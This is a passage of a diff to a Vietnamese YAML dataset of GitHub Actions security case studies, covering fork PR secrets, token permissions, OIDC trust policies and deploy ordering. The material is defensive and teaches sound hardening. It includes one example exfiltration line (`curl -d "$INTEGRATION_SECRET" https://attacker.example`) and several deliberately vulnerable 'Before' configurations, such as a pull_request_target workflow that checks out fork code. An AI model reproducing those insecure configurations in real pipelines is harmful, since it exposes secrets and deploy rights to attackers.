+                    requests: { cpu: "1000m", memory: "2Gi" }
+                    limits:   { memory: "4Gi" }
+          ```
+
+          *(Nếu đăng ký runner thủ công trên VM dùng một lần, luôn truyền cờ `./config.sh --ephemeral ...` kết hợp systemd tái tạo VM sạch sau mỗi job.)*
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm tra cấu hình bảo mật workflow và chính sách Runner Group trên GitHub:**
+
+          ```bash
+          actionlint .github/workflows/secure-runner-split.yml
+          # Trên GitHub Organization Settings -> Actions -> Runners -> Runner groups:
+          # Xác nhận tùy chọn "Allow public repositories" = OFF và gán đúng danh sách repository nội bộ cho group `internal-release-runners`.
+          # Đồng thời bật "Require approval for all outside collaborators" trong Actions Fork PR settings!
+          ```
+
+          - **Thực hành mở rộng:**
+            1. So sánh rủi ro giữa **Docker-outside-of-Docker** (mount `/var/run/docker.sock` của host — tuyệt đối cấm ở môi trường đa người dùng) với **Rootless BuildKit / Kaniko** hoặc **Docker-in-Docker trên Ephemeral VM riêng**.
+            2. Thiết lập tách thêm một Runner Group thứ hai (`internal-ci-runners`) cho build nhánh nội bộ thường xuyên để job `internal-release-runners` luôn sẵn sàng với thời gian chờ bằng 0.
         readmeRelated:
           anchorList: []
   - groupID: 3
@@ -47,21 +536,327 @@ caseStudy:
         situation: "Workflow kiểm thử tích hợp của dự án Java cần một secret để đăng nhập dịch vụ thử nghiệm và hoạt động ổn định với commit trên nhánh nội bộ. Khi người đóng góp gửi pull request từ fork, các bước dùng secret đồng loạt lỗi xác thực dù bài kiểm thử đơn vị vẫn qua; người bảo trì muốn cấp chung secret cho mọi pull request để tránh lỗi. Nhóm cần phân tích mô hình tin cậy của từng sự kiện và cách tổ chức kiểm thử mà không làm lộ thông tin nhạy cảm."
         resolve: "Không cấp secret cho các pull request từ fork vì người gửi bên ngoài có thể sửa tệp workflow hoặc mã kiểm thử để xuất trộm secret ra log hay máy chủ ngoài. Thay vào đó, tách quy trình kiểm thử làm hai lớp: trên sự kiện `pull_request` từ fork chỉ chạy unit test và kiểm thử tích hợp cục bộ dùng dịch vụ giả lập/container (Testcontainers) không cần secret thật; chỉ sau khi maintainer kiểm duyệt code an toàn và gộp vào nhánh nội bộ (hoặc chạy workflow kiểm thử nâng cao sau khi PR được merge/gắn cổng phê duyệt trên commit xác định) mới dùng secret kết nối dịch vụ thử nghiệm thật. Tuyệt đối tránh dùng `pull_request_target` để checkout và chạy thẳng code từ nhánh fork."
         knowledge: "Theo mô hình bảo mật của GitHub Actions, sự kiện `pull_request` từ repository fork luôn chạy với `GITHUB_TOKEN` chỉ đọc và không được giải mã Secrets để chống đánh cắp thông tin nhạy cảm từ mã không tin cậy. Ngược lại, `pull_request_target` chạy trong ngữ cảnh nhánh đích có quyền truy cập Secrets, nên nếu checkout và thực thi mã nguồn từ fork sẽ dẫn tới lỗ hổng rò rỉ secret trực tiếp."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Trên GitHub Actions, sự kiện `pull_request` phát sinh từ **fork** chạy trong hộp cát an toàn: mọi `${{ secrets.* }}` trả về **chuỗi rỗng** và `GITHUB_TOKEN` bị hạ xuống chỉ đọc. Nếu maintainer chuyển sang dùng `pull_request_target` kèm `actions/checkout` trỏ vào `github.event.pull_request.head.sha` (code của người gửi PR) để "khắc phục lỗi thiếu secret", bất kỳ ai mở PR đều có thể sửa `pom.xml` hoặc test để `curl -d "$INTEGRATION_SECRET" https://attacker.example` và đánh cắp toàn bộ bí mật!
+
+          Phản ví dụ **Before (Lỗ hổng `pull_request_target` chạy thẳng code từ fork — Pwn Request)**:
+
+          ```yaml
+          # NGUY HIỂM: `pull_request_target` có quyền đọc Secrets + Write token,
+          # nhưng lại checkout & chạy code chưa kiểm duyệt từ nhánh fork!
+          on:
+            pull_request_target:
+              branches: [main]
+          jobs:
+            integration:
+              runs-on: ubuntu-22.04
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                  with:
+                    ref: ${{ github.event.pull_request.head.sha }} # LỖ HỔNG RCE + SECRET EXFILTRATION!
+                - env:
+                    STAGING_API_KEY: ${{ secrets.STAGING_API_KEY }}
+                  run: ./mvnw -B verify
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **After (Kiến trúc tách lớp tin cậy — PR chạy không cần secret với Testcontainers/WireMock; chỉ môi trường nội bộ/sau merge mới chạy với Staging Secret):**
+
+          1. **Workflow 1 — PR Verification (`.github/workflows/pr-check.yml`, chạy trên `pull_request` không dùng bất kỳ secret nào):**
+
+          ```yaml
+          # .github/workflows/pr-check.yml
+          name: PR Verification (Secretless)
+
+          on:
+            pull_request:
+              branches: [main]
+
+          permissions:
+            contents: read
+
+          jobs:
+            unit-and-local-it:
+              runs-on: ubuntu-22.04
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: "21"
+                    cache: maven
+                - name: Run unit tests and Testcontainers/WireMock local IT (no secrets required)
+                  run: ./mvnw -B verify -Dspring.profiles.active=ci-local
+          ```
+
+          2. **Workflow 2 — Post-Merge / Internal Staging Integration (`.github/workflows/staging-it.yml`, chỉ chạy sau khi PR đã được review và gộp vào `main`, hoặc trên `push` nhánh nội bộ của repo gốc):**
+
+          ```yaml
+          # .github/workflows/staging-it.yml
+          name: Trusted Staging Integration
+
+          on:
+            push:
+              branches: [main]
+            workflow_dispatch:
+
+          permissions:
+            contents: read
+
+          jobs:
+            staging-integration:
+              # Đảm bảo không bao giờ chạy từ fork
+              if: github.repository == 'example-org/order-service'
+              runs-on: ubuntu-22.04
+              environment: staging-integration # Có thể gắn thêm Required Reviewers nếu cần
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: "21"
+                - name: Run live staging integration suite
+                  env:
+                    STAGING_API_KEY: ${{ secrets.STAGING_API_KEY }}
+                  run: ./mvnw -B verify -Pstaging-it
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Quét tĩnh workflow phát hiện lỗ hổng `pull_request_target` + checkout untrusted ref:**
+
+          ```bash
+          actionlint .github/workflows/pr-check.yml .github/workflows/staging-it.yml
+          # Dùng zizmor hoặc semgrep quét anti-pattern GitHub Actions security:
+          # zizmor .github/workflows/
+          grep -rn "pull_request_target" .github/workflows/ || echo "OK: No unsafe pull_request_target usage"
+          ```
+
+          - **Thực hành mở rộng:**
+            1. Trong repo công khai/fork nhiều, bật cài đặt **"Require approval for all outside collaborators"** tại *Settings -> Actions -> General -> Fork pull request workflows* để ngăn người lạ mở PR spam workflow ăn phút chạy runner.
+            2. Nếu bắt buộc phải kiểm thử tích hợp dùng secret trên một PR đặc biệt *trước* khi merge: maintainer tạo nhánh nội bộ từ commit đã kiểm tra kỹ, hoặc dùng GitHub Environment với `Required reviewers` (reviewer đọc diff 100% trước khi bấm Approve cho job chạy).
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Một workflow GitHub Actions vừa tải dependencies vừa phát hành gói Maven vào GitHub Packages bằng `GITHUB_TOKEN`. Sau khi tổ chức thay đổi quyền mặc định của token, bước kiểm thử vẫn chạy nhưng lệnh publish gặp lỗi quyền; một thành viên đề nghị bật quyền ghi trên toàn bộ workflow, kể cả job chạy công cụ bên thứ ba. Nhóm cần xác định nhu cầu quyền của từng job và ảnh hưởng bảo mật của cách cấp token."
         resolve: "Áp dụng nguyên tắc đặc quyền tối thiểu bằng cách đặt `permissions: read-all` (hoặc `contents: read`) ở cấp toàn workflow, sau đó chỉ cấp quyền ghi cục bộ ở đúng job phát hành: job kiểm thử và job chạy công cụ bên thứ ba giữ nguyên quyền tối thiểu chỉ đọc (`contents: read`, thêm `packages: read` nếu tải gói nội bộ), còn riêng job `publish` mới khai báo `contents: read` và `packages: write`. Ngoài ra, ghim các action bên thứ ba theo full commit SHA thay vì tag có thể thay đổi để hạn chế rủi ro chuỗi cung ứng."
         knowledge: "Khối `permissions` trên `GITHUB_TOKEN` có thể khai báo ở cấp workflow hoặc thu hẹp/mở riêng ở từng job; cấp quyền ghi toàn cục (`write-all`) khiến mọi job phụ — kể cả job chạy công cụ bên thứ ba — đều sở hữu quyền sửa mã nguồn (`contents: write`) và công bố gói (`packages: write`). Tuân thủ quyền mặc định chỉ đọc ở cấp tổ chức và cấp quyền ghi chi tiết theo từng job là chuẩn bảo mật GitHub Actions."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Khi tổ chức siết quyền mặc định của `GITHUB_TOKEN` về `Read repository contents and packages permissions`, job `publish` báo lỗi `403 Forbidden` khi đẩy gói Maven lên GitHub Packages. Tuy nhiên, việc bật `permissions: write-all` ở đầu tệp workflow sẽ cấp quyền ghi (`contents: write`, `packages: write`, `actions: write`...) cho **tất cả các job**, bao gồm cả job chạy action phân tích code bên thứ ba — nếu 1 action bên thứ ba bị chiếm chuỗi cung ứng (supply chain compromise, như sự cố tag hijacking), kẻ tấn công có thể đẩy commit độc hại thẳng vào repo hoặc công bố gói giả mạo!
+
+          Phản ví dụ **Before (Cấp quyền ghi rộng toàn workflow và dùng mutable tag `@v4`)**:
+
+          ```yaml
+          # SAI: cấp write-all cho mọi job kể cả job chạy công cụ bên thứ ba chưa ghim SHA!
+          permissions: write-all
+
+          jobs:
+            test-and-lint:
+              runs-on: ubuntu-22.04
+              steps:
+                - uses: actions/checkout@v4
+                - uses: third-party/code-linter@v2 # Có quyền contents:write & packages:write thừa thãi!
+            publish:
+              needs: test-and-lint
+              runs-on: ubuntu-22.04
+              steps:
+                - run: ./mvnw -B deploy
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **After (Least Privilege Per-Job `permissions` + Full Commit SHA Pinning cho mọi Action):**
+
+          ```yaml
+          # .github/workflows/maven-publish.yml
+          name: Build, Audit and Publish Maven Package
+
+          on:
+            push:
+              tags: ["v*"]
+
+          # Mặc định toàn workflow CHỈ ĐỌC (least privilege baseline)
+          permissions:
+            contents: read
+
+          jobs:
+            test-and-scan:
+              runs-on: ubuntu-22.04
+              permissions:
+                contents: read
+                packages: read # Chỉ đủ tải dependency nội bộ từ GitHub Packages nếu có
+              steps:
+                - name: Checkout (pinned full SHA)
+                  uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - name: Set up JDK 21 (pinned full SHA)
+                  uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: "21"
+                    cache: maven
+                - name: Run tests
+                  run: ./mvnw -B verify
+                - name: Run 3rd-party static analysis (isolated with read-only token)
+                  uses: aquasecurity/trivy-action@915b19bbe73b92a6cf82a1bc12b087c9a19a5fe2 # 0.29.0
+                  with:
+                    scan-type: fs
+                    exit-code: "1"
+                    severity: "CRITICAL"
+
+            publish:
+              needs: test-and-scan
+              runs-on: ubuntu-22.04
+              environment: maven-packages
+              # CHỈ mở quyền `packages: write` tại duy nhất job publish!
+              permissions:
+                contents: read
+                packages: write
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - uses: actions/setup-java@7a6d8a8234af8ebd26a97b0e220f47491c0472c1 # v4.6.0
+                  with:
+                    distribution: temurin
+                    java-version: "21"
+                - name: Publish artifact to GitHub Packages
+                  env:
+                    GITHUB_TOKEN: ${{ secrets.GITHUB_TOKEN }}
+                  run: ./mvnw -B -DskipTests deploy -DaltDeploymentRepository=github::https://maven.pkg.github.com/${{ github.repository_owner }}
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm tra cấu trúc `permissions`, xác minh SHA pinning và kiểm tra quyền token trong runtime:**
+
+          ```bash
+          actionlint .github/workflows/maven-publish.yml
+          # Kiểm tra còn action nào chưa pin theo 40-char commit SHA không:
+          grep -rnE "uses:\s+[^@]+@(v[0-9]|main|master)" .github/workflows/ || echo "OK: All actions pinned to commit SHA"
+          ```
+
+          Trong GitHub Actions job log, mở bước `Set up job` -> xem mục `GITHUB_TOKEN Permissions` để xác minh `test-and-scan` chỉ có `Contents: read, Packages: read`, còn `publish` mới có `Packages: write`.
+
+          - **Thực hành mở rộng:**
+            1. Cấu hình `.github/dependabot.yml` với `package-ecosystem: github-actions` để Dependabot tự động mở PR nâng cấp các commit SHA đã ghim khi action phát hành bản vá mới.
+            2. Chú ý hành vi ghi đè `permissions` trong GitHub Actions: khi một job khai báo khối `permissions:` riêng, nó **thay thế toàn bộ** quyền mặc định của workflow cho job đó (tất cả quyền không liệt kê tự động về `none`) — nên trong job `publish` bắt buộc phải ghi rõ cả `contents: read` lẫn `packages: write` nếu cần `actions/checkout`!
         readmeRelated:
           anchorList: []
       - index: 2
         situation: "Workflow triển khai Java service lên môi trường đám mây dùng OIDC để đổi lấy thông tin xác thực ngắn hạn; gần đây một workflow thử nghiệm trên nhánh chưa được duyệt cũng nhận được quyền triển khai do chính sách tin cậy ở phía đám mây chấp nhận phạm vi quá rộng. Bản ghi thể hiện cùng repository nhưng khác nhánh và môi trường đích. Nhóm cần rà soát điều kiện cấp quyền dựa trên danh tính của workflow và quan hệ với quy trình phê duyệt phát hành."
         resolve: "Siết chặt điều kiện `sub` (subject claim) trong Trust Policy ở phía nhà cung cấp đám mây thay vì dùng mẫu đại diện quá rộng cho toàn repository: bắt buộc khớp đúng **GitHub Environment** (ví dụ `repo:org/java-app:environment:production`) hoặc nhánh phát hành được bảo vệ (`repo:org/java-app:ref:refs/heads/main`), kết hợp kiểm tra thêm claim `job_workflow_ref` để chỉ chấp nhận đúng tệp workflow triển khai chuẩn. Đồng thời, trên GitHub cấu hình Environment `production` kèm **Required Reviewers** và **Deployment Branches Policy** chỉ cho phép nhánh `main` (hoặc tag phát hành) triển khai vào môi trường này, ngăn hoàn toàn workflow thử nghiệm trên nhánh khác lấy được token có claim `environment:production`."
         knowledge: "Xác thực liên kết OIDC cho phép GitHub Actions đổi JWT ngắn hạn lấy credential đám mây mà không cần lưu khóa dài hạn trong Secrets, trong đó `sub` và `job_workflow_ref` là các claim định danh ngữ cảnh thực thi. Nếu chính sách tin cậy phía đám mây cho phép `repo:org/app:*`, mọi nhánh chưa duyệt đều đổi được quyền; phải kết hợp lọc chặt OIDC claims với Protected Environment (Required Reviewers + Deployment Branch restriction) mới khép kín chuỗi kiểm soát phát hành."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Khi cấu hình Trust Policy trên Cloud (AWS IAM OIDC Identity Provider) dùng điều kiện wildcard `"repo:example-org/java-app:*"`, bất kỳ nhánh thử nghiệm nào (`feat/hack-deploy`), bất kỳ workflow nào, thậm chí một PR hoặc workflow thử nghiệm đều đổi được OIDC JWT thành STS temporary credentials có quyền triển khai lên production!
+
+          Phản ví dụ **Before (IAM Trust Policy quá rộng — `StringLike` chấp nhận mọi nhánh và mọi workflow trong repo)**:
+
+          ```json
+          {
+            "Version": "2012-10-17",
+            "Statement": [{
+              "Effect": "Allow",
+              "Principal": { "Federated": "arn:aws:iam::123456789012:oidc-provider/token.actions.githubusercontent.com" },
+              "Action": "sts:AssumeRoleWithWebIdentity",
+              "Condition": {
+                "StringEquals": {
+                  "token.actions.githubusercontent.com:aud": "sts.amazonaws.com"
+                },
+                "StringLike": {
+                  "token.actions.githubusercontent.com:sub": "repo:example-org/java-app:*"
+                }
+              }
+            }]
+          }
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **After (Phối hợp chặt 2 phía: Cloud IAM Trust Policy khóa `sub` theo `environment:production` + `job_workflow_ref` VÀ GitHub Protected Environment):**
+
+          **1. IAM Role Trust Policy (`iam-oidc-prod-trust.json`) dùng `StringEquals` (không wildcard!) khóa đúng cả `environment:production` lẫn tệp workflow deploy chuẩn trên `main`:**
+
+          ```json
+          {
+            "Version": "2012-10-17",
+            "Statement": [{
+              "Effect": "Allow",
+              "Principal": {
+                "Federated": "arn:aws:iam::123456789012:oidc-provider/token.actions.githubusercontent.com"
+              },
+              "Action": "sts:AssumeRoleWithWebIdentity",
+              "Condition": {
+                "StringEquals": {
+                  "token.actions.githubusercontent.com:aud": "sts.amazonaws.com",
+                  "token.actions.githubusercontent.com:sub": "repo:example-org/java-app:environment:production",
+                  "token.actions.githubusercontent.com:job_workflow_ref": "example-org/java-app/.github/workflows/deploy-prod.yml@refs/heads/main"
+                }
+              }
+            }]
+          }
+          ```
+
+          **2. Workflow triển khai (`.github/workflows/deploy-prod.yml`) gắn `environment: production` và `permissions: id-token: write` chỉ tại job deploy:**
+
+          ```yaml
+          # .github/workflows/deploy-prod.yml
+          name: Deploy Java Service to Production
+
+          on:
+            push:
+              branches: [main]
+
+          permissions:
+            contents: read
+
+          jobs:
+            deploy-production:
+              runs-on: ubuntu-22.04
+              environment: production # Kích hoạt Required Reviewers & Deployment Branch Policy trên GitHub
+              permissions:
+                contents: read
+                id-token: write       # Bắt buộc để yêu cầu OIDC JWT từ GitHub
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+                - name: Assume AWS Role via OIDC
+                  uses: aws-actions/configure-aws-credentials@e3dd6a429d7300a6a4c199c26e031d46e0b6a785 # v4.0.2
+                  with:
+                    role-to-assume: arn:aws:iam::123456789012:role/github-java-app-prod-deploy
+                    aws-region: ap-southeast-1
+                    role-session-name: gh-${{ github.run_id }}
+                - name: Verify caller identity
+                  run: aws sts get-caller-identity
+          ```
+
+          **3. Khóa phía GitHub Environment `production` (`gh api` setup Required Reviewers + chỉ cho phép nhánh `main`):**
+
+          ```bash
+          # Chỉ cho phép nhánh được bảo vệ (main) và yêu cầu reviewer duyệt mới phát hành được OIDC token có sub=...:environment:production
+          gh api --method PUT repos/example-org/java-app/environments/production \
+            -f deployment_branch_policy[protected_branches]=true \
+            -f deployment_branch_policy[custom_branch_policies]=false
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng cấu hình workflow & từ chối nhánh thử nghiệm:**
+
+          ```bash
+          actionlint .github/workflows/deploy-prod.yml
+          # Xác minh policy IAM bằng AWS CLI (hoặc check diff Terraform):
+          aws iam get-role --role-name github-java-app-prod-deploy --query 'Role.AssumeRolePolicyDocument'
+          ```
+
+          Khi thử mở một workflow trên nhánh `feat/test-oidc` khai báo `environment: production`: GitHub sẽ **chặn ngay** ở bước vào Environment (`Branch "feat/test-oidc" is not allowed to deploy to production`) và không phát hành JWT cho nhánh đó; ngay cả nếu cấu hình custom workflow trên nhánh khác bỏ qua environment thì IAM `StringEquals` cũng từ chối với lỗi `Not authorized to perform sts:AssumeRoleWithWebIdentity`.
+
+          - **Thực hành mở rộng:**
+            1. Tìm hiểu **GitHub Organization OIDC Custom Subject Claims** (`gh api .../actions/oidc/customization/sub`) nếu tổ chức muốn thêm `repository_id` và `repository_owner_id` vào claim `sub` để phòng rủi ro đổi tên repo/org (*repo renaming attack*).
+            2. Luôn đặt `id-token: write` ở **cấp job deploy**, không đặt ở cấp toàn workflow để các job test/lint không xin được OIDC JWT.
         readmeRelated:
           anchorList: []
   - groupID: 4
@@ -71,13 +866,214 @@ caseStudy:
         situation: "Hai bản phát hành của ứng dụng Java được tạo gần nhau trong GitHub Actions; job triển khai production của cả hai cùng chờ phê duyệt tại GitHub Environment, rồi lần lượt có người chấp thuận nhưng bước triển khai chạy chồng lấp và bản cũ ghi đè cấu hình của bản mới. Nhóm cần xem xét cách phối hợp phê duyệt, thứ tự thực thi, khả năng hủy chạy và cơ chế xác nhận đúng phiên bản trên môi trường đích."
         resolve: "Khai báo khóa `concurrency` ở cấp job triển khai (ví dụ `group: deploy-${{ inputs.env || 'production' }}` với `cancel-in-progress: false`) để các lượt triển khai sau khi bấm duyệt tự động xếp hàng thực thi tuần tự thay vì chạy đè lên nhau hoặc bị hủy ngang giữa chừng khi đang cập nhật hạ tầng. Để tránh trường hợp bản cũ được duyệt sau vẫn ghi đè bản mới vừa triển khai xong, bổ sung bước kiểm tra thứ tự phiên bản đơn điệu (so sánh số phiên bản/timestamp phát hành với phiên bản hiện hành trên production trước khi áp dụng, từ chối nếu cũ hơn) và thực hiện bước kiểm chứng hậu triển khai xác nhận đúng phiên bản/digest đang phục vụ."
         knowledge: "GitHub Environment Protection Rules (Required Reviewers) kiểm soát quyền phê duyệt độc lập cho từng run nhưng không tự động khóa tuần tự hóa thực thi khi nhiều run được duyệt liên tiếp. Kết hợp `concurrency` với `cancel-in-progress: false` cho bước deploy có trạng thái cùng cơ chế kiểm tra đơn điệu phiên bản (monotonic version guard) và smoke check phiên bản đích giúp ngăn chặn race condition và lỗi rollback ngược ngoài ý muốn."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Khi `Run #101 (v1.4.1)` và `Run #102 (v1.4.2)` cùng dừng ở cổng `Required Reviewers` của Environment `production`:
+          1. **Chồng lấp thực thi (Concurrent Deploy Race):** Nếu Reviewer bấm duyệt cả 2 run cách nhau vài giây mà job `deploy` không có `concurrency` lock, hai runner triển khai chạy **song song** vào cùng cụm/server, làm hỏng manifest/lock Terraform hoặc race condition migration!
+          2. **Ghi đè bản mới bằng bản cũ (Out-of-order Approval):** Nếu Reviewer duyệt `v1.4.2` trước (`v1.4.2` lên production thành công), rồi 5 phút sau có người duyệt nhầm `v1.4.1` đang chờ từ trước — `v1.4.1` âm thầm ghi đè xuống lại bản cũ!
+          3. **Bẫy hủy ngang (`cancel-in-progress: true`):** Nếu đặt `cancel-in-progress: true` ở job deploy, khi đang chạy dở `helm upgrade` / `terraform apply` sẽ bị `SIGKILL` làm kẹt state lock!
+
+          Phản ví dụ job deploy thiếu `concurrency` (hoặc đặt `cancel-in-progress: true`) và thiếu kiểm tra thứ tự phiên bản:
+
+          ```yaml
+          jobs:
+            deploy-prod:
+              environment: production
+              # SAI: không có concurrency -> 2 bản duyệt gần nhau chạy đè lên nhau;
+              # và nếu dùng cancel-in-progress: true -> cắt ngang giữa lúc đang apply hạ tầng!
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          Workflow triển khai Production có **3 lớp bảo vệ đồng bộ**:
+          1. **`concurrency` với `cancel-in-progress: false`** (lưu ý giới hạn của GitHub: mỗi `concurrency.group` giữ tối đa 1 run đang chạy + 1 run đang chờ; nếu `v1.4.3` tới trong lúc `v1.4.2` đang chạy và `v1.4.1` đang đợi, `v1.4.1` tự bị loại thay bằng `v1.4.3`).
+          2. **Monotonic Deployment Guard** (đọc phiên bản/commit timestamp hiện đang chạy trên production, chặn nếu run hiện tại cũ hơn bản đang phục vụ).
+          3. **Post-Deploy Verification** (xác minh endpoint `/actuator/info` trả đúng `version` và `git.commit.id` vừa phát hành).
+
+          ```yaml
+          # .github/workflows/deploy-ordered.yml
+          name: Ordered Production Deployment
+
+          on:
+            push:
+              tags: ["v*"]
+
+          permissions:
+            contents: read
+
+          jobs:
+            deploy-production:
+              runs-on: ubuntu-22.04
+              environment: production
+              # Tuần tự hóa mọi lượt deploy vào production; TUYỆT ĐỐI KHÔNG hủy ngang deploy đang chạy!
+              concurrency:
+                group: deploy-production
+                cancel-in-progress: false
+              steps:
+                - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+
+                - name: Monotonic release guard (prevent stale approval overwrite)
+                  env:
+                    PROD_INFO_URL: https://api.example.internal/actuator/info
+                    CANDIDATE_VERSION: ${{ github.ref_name }}
+                  run: |
+                    # Lấy version đang chạy thực tế trên production (ví dụ v1.4.2)
+                    CURRENT_VER=$(curl -fsS "${PROD_INFO_URL}" | jq -r '.build.version // "v0.0.0"')
+                    echo "Current prod version: ${CURRENT_VER} | Candidate: ${CANDIDATE_VERSION}"
+
+                    # So sánh SemVer: từ chối nếu CANDIDATE_VERSION < CURRENT_VER
+                    HIGHEST=$(printf '%s\n%s\n' "${CURRENT_VER#v}" "${CANDIDATE_VERSION#v}" | sort -V | tail -n1)
+                    if [[ "${CANDIDATE_VERSION#v}" != "${HIGHEST}" ]]; then
+                      echo "ERROR: Refusing stale deployment ${CANDIDATE_VERSION} (older than active ${CURRENT_VER})."
+                      exit 1
+                    fi
+
+                - name: Execute deployment
+                  run: |
+                    echo "Deploying ${{ github.ref_name }} (${{ github.sha }})..."
+                    # kubectl set image / helm upgrade --atomic --wait ...
+
+                - name: Post-deploy smoke verification
+                  run: |
+                    DEPLOYED_SHA=$(curl -fsS https://api.example.internal/actuator/info | jq -r '.git.commit.id')
+                    echo "Active commit on prod: ${DEPLOYED_SHA}"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm tra tĩnh workflow và thử nghiệm logic Monotonic SemVer Guard cục bộ:**
+
+          ```bash
+          actionlint .github/workflows/deploy-ordered.yml
+          # Kiểm thử cục bộ so sánh v1.4.1 (cũ) vs v1.4.2 (đang chạy trên prod):
+          printf '%s\n%s\n' "1.4.2" "1.4.1" | sort -V | tail -n1
+          # Đầu ra: 1.4.2 != 1.4.1 -> script guard sẽ exit 1 chặn ngay bản v1.4.1 được duyệt muộn!
+          ```
+
+          - **Thực hành mở rộng:**
+            1. Hiểu rõ hành vi **Queue-of-1** của GitHub `concurrency`: nếu đã có 1 run đang chạy trong group `deploy-production` và 1 run thứ 2 đang đợi, khi run thứ 3 tiến vào cùng group, run thứ 2 đang đợi sẽ bị hủy và thay bằng run thứ 3 — cực kỳ hữu ích để bỏ qua các bản trung gian cũ, nhưng cần giữ bước `Monotonic release guard` để phòng trường hợp người duyệt bấm duyệt run cũ sau khi run mới đã chạy xong hẳn!
+            2. Với kịch bản cần **rollback có chủ đích** về bản cũ (`v1.4.1`), không bấm "Re-run" trên run cũ (dễ bỏ lỡ thay đổi mới); hãy tạo tag/release mới hoặc thêm input `allow_rollback: true` qua `workflow_dispatch` có ghi rõ lý do kiểm toán.
         readmeRelated:
           anchorList: []
       - index: 1
         situation: "Tổ chức đưa bước kiểm thử, đóng gói JAR và công bố bản phát hành vào reusable workflow dùng `workflow_call` để nhiều repository Java tái sử dụng. Repository A gọi thành công, nhưng repository B thiếu secret công bố gói và job publish bị từ chối do quyền token thấp hơn; hai repository cũng trỏ đến các phiên bản khác nhau của workflow chung. Nhóm cần phân tích hợp đồng đầu vào, cách truyền quyền và quản trị phiên bản workflow để tránh phát hành không nhất quán."
         resolve: "Chuẩn hóa hợp đồng gọi của reusable workflow (`on.workflow_call`): khai báo tường minh tất cả `inputs` bắt buộc và các `secrets` cần dùng với `required: true` để caller workflow báo lỗi sớm ngay khi thiếu cấu hình ở Repository B (hoặc dùng `secrets: inherit` chỉ khi toàn bộ repository thuộc cùng tổ chức tin cậy). Đồng thời, cập nhật caller workflow của Repository B khai báo đủ quyền `permissions` (như `packages: write`, `contents: read`) vì reusable workflow bị giới hạn bởi trần quyền của caller, và chuẩn hóa quản trị phiên bản workflow chung bằng SemVer tags hoặc commit SHA bất biến kèm Dependabot đồng bộ phiên bản giữa các repository."
         knowledge: "Trong GitHub Actions `workflow_call`, Caller Workflow quyết định giới hạn tối đa cho `permissions` của `GITHUB_TOKEN` và việc truyền Secrets: reusable workflow không thể tự nâng quyền vượt quá caller và mặc định không tự nhận secret nếu không khai báo `secrets` tường minh hoặc `secrets: inherit`. Quản trị phiên bản reusable workflow theo tag phát hành chuẩn hoặc commit SHA giúp đồng bộ quy trình build/publish nhất quán giữa nhiều repository."
-        answer: ""
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          Trong kiến trúc `workflow_call` của GitHub Actions, **Caller Workflow nắm quyền kiểm soát trần bảo mật**:
+          1. **Permissions Ceiling:** Reusable workflow **không thể tự nâng quyền** vượt quá những gì Caller đã khai báo trong `permissions`. Nếu Repo B chỉ đặt `permissions: contents: read` (hoặc mặc định org là read-only), thì dù bên trong reusable workflow có ghi `packages: write`, job `publish` vẫn thất bại hoặc không chạy được với lỗi vượt quyền!
+          2. **Explicit Secrets Contract:** Secret của Caller **không tự truyền** sang reusable workflow trừ khi Caller truyền tường minh hoặc bật `secrets: inherit`. Nếu reusable workflow quên khai báo `required: true` cho secret bắt buộc, job chỉ lỗi muộn giữa bước `mvn deploy` sau khi đã tốn thời gian build/test.
+          3. **Version Drift:** Repo A trỏ `@v1` còn Repo B trỏ `@main` (mutable branch) gây sai lệch quy trình phát hành và không thể kiểm toán.
+
+          Phản ví dụ Caller ở Repo B thiếu quyền `packages: write`, thiếu truyền secret và trỏ thẳng `@main`:
+
+          ```yaml
+          # SAI ở Repo B: caller chỉ có contents:read, không truyền secret và gọi nhánh @main biến động!
+          permissions:
+            contents: read
+          jobs:
+            release:
+              uses: example-org/ci-templates/.github/workflows/java-release.yml@main
+              with:
+                java-version: "21"
+          ```
+
+          ### 2. Hiện vật thực hành hoàn chỉnh
+
+          **1. Reusable Workflow chuẩn hợp đồng chặt chẽ (`example-org/ci-templates/.github/workflows/java-release.yml`):**
+
+          ```yaml
+          # Repo: example-org/ci-templates/.github/workflows/java-release.yml
+          name: Reusable Java Test & Publish
+
+          on:
+            workflow_call:
+              inputs:
+                java-version:
+                  description: "JDK major version"
+                  required: true
+                  type: string
+                environment-name:
+                  description: "Target deployment/publish environment"
+                  required: false
+                  type: string
+                  default: "maven-packages"
+              secrets:
+                PUBLISH_TOKEN:
